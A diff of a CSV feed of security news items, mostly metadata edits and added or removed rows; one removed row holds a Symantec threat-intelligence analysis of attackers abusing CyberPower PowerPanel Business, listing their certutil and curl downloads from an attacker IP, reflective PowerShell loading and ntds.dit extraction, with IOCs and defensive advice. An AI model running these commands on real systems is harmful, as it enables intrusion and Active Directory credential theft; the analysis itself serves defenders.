@@ -73,7 +73,7 @@ snowgirl[.]zki[.]lol ingest[.]zki[.]lol 5[.]161[.]217[.]124
 Files
 
 04b30666c874f522bd1af91deef2b19a4dba7f1ed55ae1a9546b6c2f2fdac7b3 937ad04de87892a1956cee1bb22beddb810740978308f8a1b7d8e5c2f810812c 8996ab82a143d5847bc314b602fe1b43017f292ff9e547e025758f2c99eec678 2a9b7177b71e68e0e37ab4b981844744e468a06c83e0112139207e112a89ef58 aef6249d5e30a2ecbac3ae595ad44f405d3ecafbbd2dd8683a5cbe69efc23fdd",first-party,2,full
-74071a05ba87,74071a05ba87,2026-12-17 00:00 UTC,Product & Roadmap,Secureworks,Anthropic News,AI Security,Article,Introducing Claude Conjectures,https://www.anthropic.com/conjectures,"For example, sharks are famous for their sense of smell, but have only a few dozen known smell-receptor genes; Claude found an overlooked group of genes—often hundreds or...","Over the past two months, our molecular biology team has worked with teams of Claude agents to make tens of thousands of candidate discoveries. The agents analyzed publicly available genomics data, using existing techniques and new ones developed with our team. We’re now sharing a curated list of several hundred of these candidates as Claude Conjectures: an open catalog in which researchers can examine the evidence behind each one and take up those they find compelling for further research. We’re also starting a grant program, providing up to $100 million in funding for scientists to pursue these conjectures.
+74071a05ba87,74071a05ba87,2026-12-17 00:00 UTC,Product & Roadmap,Secureworks,Anthropic Research,AI Security,Article,Introducing Claude Conjectures,https://www.anthropic.com/conjectures,"For example, sharks are famous for their sense of smell, but have only a few dozen known smell-receptor genes; Claude found an overlooked group of genes—often hundreds or...","Over the past two months, our molecular biology team has worked with teams of Claude agents to make tens of thousands of candidate discoveries. The agents analyzed publicly available genomics data, using existing techniques and new ones developed with our team. We’re now sharing a curated list of several hundred of these candidates as Claude Conjectures: an open catalog in which researchers can examine the evidence behind each one and take up those they find compelling for further research. We’re also starting a grant program, providing up to $100 million in funding for scientists to pursue these conjectures.
 
 The catalog spans the tree of life. It includes conjectures about:
 
@@ -1491,7 +1491,6 @@ CISA guidance: Secure Connectivity Principles for Operational Technology (OT) (J
 CISA joint guidance: Principles for the Secure Integration of Artificial Intelligence in Operational Technology (December 2025)
 
 NIST community profile: NIST IR 8596: Cybersecurity Framework Profile for Artificial Intelligence (Cyber AI Profile) (preliminary draft)",first-party,1,full
-c2365895ab8b,c2365895ab8b,2026-12-11 08:00 UTC,General Security News,Secureworks,Google News: PwC,N/A,Article,Resilient manufacturing: Seven no-regret investments for uncertainty,https://news.google.com/rss/articles/CBMitAFBVV95cUxQVzc3bmJlWjdSYjRfOUhxSVc0NG05VGpFWjBUaEVTNmFoSzVQQjVqdWZ0RFZNWGUwRHZDQ1hkRERaakstZFFmVXltaEVxWTd3XzI3LVFpVmt5eW1jMHNDTEotV2dXUVlnUDJTNG1wOHNaajlCOTBGUHQwX2VSSkpnMFphMmdTVUlNY3RkNWtKVzhqeHBWbk1ERXhydUUzMEZfamo4UUpRNmxnSWp6R05ESjY3YlE?oc=5,,,aggregator,0,none
 178b6bd51dc2,178b6bd51dc2,2026-12-10 18:42 UTC,General Security News,Secureworks,Cato Networks Blog,Other/General,Article,What Post-Quantum Cryptography Reveals About Cato’s Architecture,https://www.catonetworks.com/blog/what-post-quantum-cryptography-reveals-about-catos-architecture/,"A change to a foundational security standard can require new capabilities across an entire network, including on equipment that was purchased years before the requirement emerged","AI is compressing the time between a technological innovation and the moment enterprises have to respond. Security requirements can change faster than the hardware refresh and patch cycles that govern much of enterprise infrastructure. A change to a foundational security standard can require new capabilities across an entire network, including on equipment that was purchased years before the requirement emerged.
 
 For Cato customers, modernization continues after deployment. As the Cato SASE Cloud evolves, the network they already rely on can gain new protections. The move to post-quantum cryptography (PQC) shows what that means when a security transition moves faster than the infrastructure lifecycle.
@@ -1526,6 +1525,8 @@ The post What Post-Quantum Cryptography Reveals About Cato’s Architecture appe
 4c71efc60249,4c71efc60249,2026-12-10 08:00 UTC,General Security News,Secureworks,OpenAI Blog,Other/General,Article,Reconstructing molecular structures with AI,https://openai.com/index/reconstructing-molecular-structures-with-ai,Cryo-EM allows scientists to determine molecular structures by imaging particles in a thin layer of ice,"Cryo-EM allows scientists to determine molecular structures by imaging particles in a thin layer of ice. The microscope records noisy, two-dimensional images of particles in different orientations. To reconstruct a density map, scientists must recover the molecule’s structure from terabytes of noisy images. They repeatedly inspect intermediate results and adjust the analysis, deciding which particles to retain, which symmetries to apply and whether further refinement improves the map. Once the map is sufficiently detailed, scientists can build an atomic model that fits the density, describing the positions of individual atoms within the molecular complex. These steps require substantial computation and expert judgment, and can take weeks of work.",first-party,1,full
 b9bd8553771e,b9bd8553771e,2026-12-09 08:00 UTC,Business & Industry News,Secureworks,Google News: WWT,N/A,Article,"TerraFlow Energy partners with Dell, Nvidia, WWT, and DG Matrix to pilot flow battery power and modular data center infrastructure for AI",https://news.google.com/rss/articles/CBMiigJBVV95cUxQX181cDZjcFhTUVVkaGtrOHlHUEhGcVlfLWJ5NlJIc29UN2xlUDBJbHBTdUJkU0ZzcXNGbHdkNzJqZ1l4NmZWVkxjeXlUQXBPQkJiajctZEpGU0toQXZINnpWRUt6bTZER3JjZVpEem1DSXRWeHRwWWxzTGZCUFp6ZHE0eGNlSl96b3FNVk1PUFpBRGhuazFjV2xvUGRjREdIc2k2c201LUZLRWlSVnZUQnVpMlcxQWpraFotbUdQakYxVGlSbzB6WS1MYXhKc3BiUDd3d1lqVkdqYjVmYmFPbGdYNmNDQkVQclI1Y3FNVmduSm1QcUtHM2lRU1Q1NFJURnVjeUhkTzUyZw?oc=5,,,aggregator,0,none
 f1d72bb18d27,f1d72bb18d27,2026-12-07 18:20 UTC,"Policy, Legal & Compliance",Secureworks,Dark Reading,Compliance Management,Article,Access Reviews Are Compliance Theater; Here's What Actually Reduces Risk,https://www.darkreading.com/cybersecurity-operations/access-reviews-are-compliance-theater-what-reduces-risk,,,press,1,none
+02a1d407ac92,02a1d407ac92,2026-12-01 08:00 UTC,General Security News,Secureworks,Google News: NCC Group,N/A,Article,Opinion: How prepared is EV charging infrastructure for rising cyber threats?,https://news.google.com/rss/articles/CBMirAFBVV95cUxNdmpVbk1qbkpiUWpuUzhNbllxaFh0VkVreXNXb05vQS00Mk1IRVpWWWwzUUhnR0lrNmVKM05zaDIyV0FSSDlPUGJURlBQVXV6cW5mS0dqNGNfSm9uSGFlNVZxSkNObHVHTE9wUnFKeDJrTXhUcXZTenQwN0ktNDhWRHlOOTFQUUVYSVY1M1lzZ002ekhQQ2g3a2ZGMS10QWFuaTRscUJmNV9vaWxH?oc=5,,,aggregator,0,none
+d87a8accfe03,d87a8accfe03,2026-12-01 08:00 UTC,General Security News,Secureworks,Google News: Trellix,N/A,Article,Manufacturing Faces Highest Industrial Threat Detections,https://news.google.com/rss/articles/CBMizwFBVV95cUxPVk8wbE00d0JFWUJyWG9MTFRLLVJBa1lnVm5WVl9pdzN0RHNqbTI0WUxBUkNQcjI1RW1RWFpKeldNanpQMjJEcExuamhydGtUVE16TGFDdGthbHp5RXVmWWllaW1Ic0V0SnFTdklpZ1BtWkFuektrZnVTS3Y0UE91TWZYd1F3dFo3UnJGQXZESzgxQWNKLXFGdWRuZklPTkl1QVZydnVMUjNWcmFNODBMVm5nY1lwd3lvV3hteUpnMFljaUl4eUNMbFFxck9NR1k?oc=5,,,aggregator,0,none
 58e398fd3c20,58e398fd3c20,2026-12-01 00:00 UTC,"Attacks, Breaches & Threat Intel",Secureworks,Recorded Future,AI Security; Threat Intelligence; Attack Surface Discovery,Article,Tracking the Evolving Infrastructure Behind AI-Assisted Attacks,https://www.recordedfuture.com/blog/ai-assisted-attack-infrastructure,"While these tools are intended to help defenders better understand their own attack surface, threat actors have adopted them to find and exploit weaknesses in target networks","Summary
 
 Insikt Group’s tracking shows that AI-assisted offensive tools remain widely deployed, even after their developers restricted access to some of them. ARTEX AI, linked to attacks against South Korean financial institutions, remained the most commonly observed framework in late November 2026. The total number of hosts running ARTEX AI or similar tools changed little over the month, but this does not mean hosting infrastructure was consistent: around 40% of hosts observed in the last week of November were not seen in the first week, suggesting frequent host turnover.
@@ -1680,172 +1681,3 @@ Archives or executables appearing in user-writable locations
 New scheduled tasks, new Run keys, or unexpected SSH connections
 
 Like what you just read? Join us every month for Tradecraft Tuesday—our live webinar where we expose hacker techniques and talk nerdy with live demos. Snag your spot now!",first-party,3,full
-6c3f18be537b,6c3f18be537b,2026-11-18 11:00 UTC,General Security News,Secureworks,Broadcom/Symantec Blog,Endpoint Security,Article,Behind the Power Outage: Unmasking a New Intrusion Vector in Enterprise Infrastructure Tools,https://www.security.com/threat-intelligence/power-management-software-attack-vector,"Significance In this attack, we have seen how attackers abused the legitimate documented features of a widely used and trusted application, CyberPower’s PowerPanel Business...","Stage 3: Use the channel as a general remote shell
-
-As expected, the attacker did not use their access for triggering actions from power events. Instead, they just used it to run arbitrary commands. Each command below was executed by the PPB service through cmd.exe.
-
-Command run by ppbed.exe → cmd.exe
-
-Purpose
-
-certutil -urlcache -f http://84[.]200[.]205[.]145/ NUL
-
-Test that the DC can reach the attacker's server
-
-certutil -decode C:\Windows\Temp\dt.exe.b64 C:\Windows\Temp\dt.exe
-
-Decode a staged binary
-
-curl.exe -v -m 25 http://84[.]200[.]205[.]145:55557/junk50k.bin -o C:\Windows\Temp\junk.bin
-
-Ingress Tool Transfer
-
-certutil -hashfile C:\Windows\Temp\wupd.exe MD5
-
-Verify a download
-
-C:\Windows\Temp\hello.exe
-
-Payload Execution
-
-powershell -ep bypass -c ""....EntryPoint.Invoke(…)"" (from ppgxrte.cmd)
-
-Reflective load of the same assembly
-
-certutil -decode …\rs.b64 …\rs.ps1
-
-Stage a PowerShell script
-
-netstat -an
-
-List connections
-
-certutil -decode …\bde_l.b64 …\bde_local.ps1
-
-Stage another PowerShell script
-
-dt.exe, wupd.exe and hello.exe were each downloaded from hxxp://84[.]200[.]205[.]145:55556/ as dt.bin, wupd.bin and hello.bin. wupd.exe is detected as MSIL.Killav!gen1, a .NET antivirus killer. The base64 blob in the PowerShell command decodes to a 4,096-byte .NET PE, byte-identical to hello.exe (SHA-256 d8ae46604dc4eab411977764bd923af686aea117fb33304520d928f1d382ef0e), whose only function is to print a greeting. It serves as a test to show that the reflective-load path works.
-
-Stage 4: Collect the Active Directory database, revising the scripts until it works
-
-The attackers were seen iteratively developing their data collection scripts on the fly. Scripts were executed, and results logged and checked, before further changes were made and executed again. Several iterations were made until the script achieved the required results.
-
-Script (staged via extcmd)
-
-Purpose
-
-ppskbcx.cmd
-
-Exports a copy of the Active Directory database (ntds.dit) using ntdsutil
-
-ppgxrte.cmd
-
-Load an embedded .NET program into memory
-
-ppgtpui.cmd
-
-Changes to run in the background with output sent to a log file
-
-ifm.cmd
-
-The same ntdsutil export
-
-ifm2.cmd
-
-The same export, plus a log file and a “done” marker file
-
-ifm3.cmd
-
-The same export, with a timestamp, tool check, and exit code written to the log
-
-ppotuff.cmd
-
-Saves the SYSTEM registry hive, then copies ntds.dit from a shadow copy with esentutl
-
-ifm4.cmd, ppinthw.cmd
-
-Copy ntds.dit from a shadow copy with esentutl
-
-The cycle of writing a script, uploading it, running it, checking results and then adjusting, bears the hallmarks of an interactive operation with a human at the keyboard. The pivot from ntdsutil ifm to esentutl /vss enables the attacker to copy a locked ntds.dit file via the Volume Shadow Copy service instead.
-
-Stage 5: Launch an implant from the same channel
-
-After the collection scripts are finished, PowerShell was used to start C:\Windows\System32\config\systemprofile\AppData\Local\50679f292a1\upnpcont.exe. The process lineage is: ppbed.exe → cmd.exe → powershell.exe → upnpcont.exe.
-
-The file upnpcont.exe is a name associated with a Microsoft UPnP component. It does not belong to a SYSTEM profile directory. It was observed loading atl.dll from the same directory with an unknown reputation. This pattern of using an old, trusted executable paired with an unknown DLL in a user-profile path is the typical pattern of the DLL side-loading technique.
-
-Processes spawned by the implant keep ppbed.exe as the root of their lineage. The command, vssadmin create shadow /for=C: and the later robocopy collection task ran from this chain: vssadmin.exe ← powershell.exe ← upnpcont.exe ← powershell.exe ← cmd.exe ← ppbed.exe ← services.exe.
-
-Significance
-
-In this attack, we have seen how attackers abused the legitimate documented features of a widely used and trusted application, CyberPower’s PowerPanel Business edition, to enable them to execute commands, while masquerading as the application itself. The command execution feature in its console enables admins to run scripts to handle power failures, but this feature is a double-edge sword that can be abused by attackers. It simply accepts a script, stores it, and runs it as SYSTEM through a signed service on a server that often sits in a privileged position.
-
-In this case, the attacker's tooling was almost entirely reliant on built-in Windows tools (certutil, ntdsutil, esentutl, reg, vssadmin, robocopy, wmic), along with a side-loaded implant, so defenders need to check the parent process for a meaningful indicator.
-
-What this attack shows is that UPS, power-management, and other infrastructure software should be treated like any other potentially dual-use RMM product; used with network restrictions, unique credentials, vigilant patching, and process-level monitoring.
-
-While we have not attributed this activity to a known actor, the interactive development of a data collection script during the attack points to a threat actor with live-human presence at the keyboard. Motivations of the attackers are unclear as no exfiltration or final payload such as ransomware was seen.
-
-Recommendations
-
-Locate all PPB console instances and restrict TCP port 3052 to named administrator hosts. Do not expose it to the internet, other servers, or user networks.
-
-Change the default administrator password, ensure patches are up to date
-
-Audit extcmd and temp\profile\extcmd paths on every PPB host and compare them with the product defaults. Treat any unknown scripts as hostile and review the console's event-to-command assignments.
-
-Review the techniques and indicators in this document. If you find them, assume Active Directory credentials are exposed and plan a krbtgt reset and wider credential rotation.
-
-Treat machines running power-management software as high-value assets and defend accordingly.
-
-Protection
-
-If an IOC is malicious and the file is available to us, Symantec Endpoint products will detect and block that file.
-
-Indicators of Compromise
-
-File indicators
-
-22b8f2776f1c941d8240ee4243da537147f8d2ee4d859a68038335da7b0d7688 – ppskbcx.cmd (ntdsutil ifm)
-
-04206431c83d1d81726e56fffb5166c0a7f138eb366e5aa918dee54af1ef22b5 – ppgtpui.cmd (ntdsutil ifm, background with log)
-
-899f072c505e56ed65b4ea5d64ab3bc0f98c39366b2c413c988551843e729451 – ppgxrte.cmd (reflective .NET load)
-
-76670eaadda9806c9aefa91c2ee4f2a33dcf8124574721a6ff072f19e7c03514 – pppwngl.cmd (reflective .NET load with try/catch)
-
-839300af16b7117adf05751e1847e1e026146d388cc328a179ba799eb1c9c229 – ppotuff.cmd (reg save, esentutl /vss)
-
-2776cfcdd46264043b823adaf37e0c85d0efd3b46d5fdbb72219535061d44b86 – ppinthw.cmd (esentutl /vss)
-
-1949894c26e03d6f15ed7f4393a89dbd52f8acc62959d3d5e4f695d6a19c6d9c – upload_[RANDOM].tmp (Tomcat upload temp file)
-
-AD collection scripts
-
-cbd790d052a57d18f1cd58fe4c9887340eec5d38bfae105caf0d222f30a856d5 – ifm.cmd
-
-c3f6aa4dc9cdbcd2cfdacd18e59e0c1af0406d59d1f81cd962ac3cde60626ee8 – ifm.cmd
-
-b0d382443411a7986ce7eda473c3e8ed787de9083db71deb4ea0539ed74c0c25 – ifm.cmd
-
-9abbcb4ac9a98690c666a2e843facf62af773d078db40570f08f052b0e42003f – ifm2.cmd
-
-c2454052f49e43226f69413ce58ba0bb3a2d89e7a52f32ef8adbf0961bb838c2 – ifm3.cmd
-
-8ee88ef957597fd4788ae9da4463dcbecec0f1969e6573204f4263f99f46b125 – ifm4.cmd
-
-Staged tools and loaders
-
-3d73d5342a11dce35081e70a4ea75d39ad65bc6d480337bd33c1d2e0ba4090ee – dt.exe
-
-12e716f48875befa978ff4a78a0b99a18b1809fc5bcc34c761158875da611aa8 – dt.exe
-
-bdea608430fbf6384ce518a542af3e0e69a685980ef826f7db3de20d4c835e26 – wupd.exe
-
-d8ae46604dc4eab411977764bd923af686aea117fb33304520d928f1d382ef0e – hello.exe
-
-Implant and side-loaded DLL
-
-5b2285f788eec4d17bf18d85795d457f40f7598bbab2697919f5810f54a9c3fe – upnpcont.exe
-
-d4032e61aa9ef01a5a174a90beffa5a27dd21b36e653ce5304907787554b7d95 – atl.dll",first-party,1,full
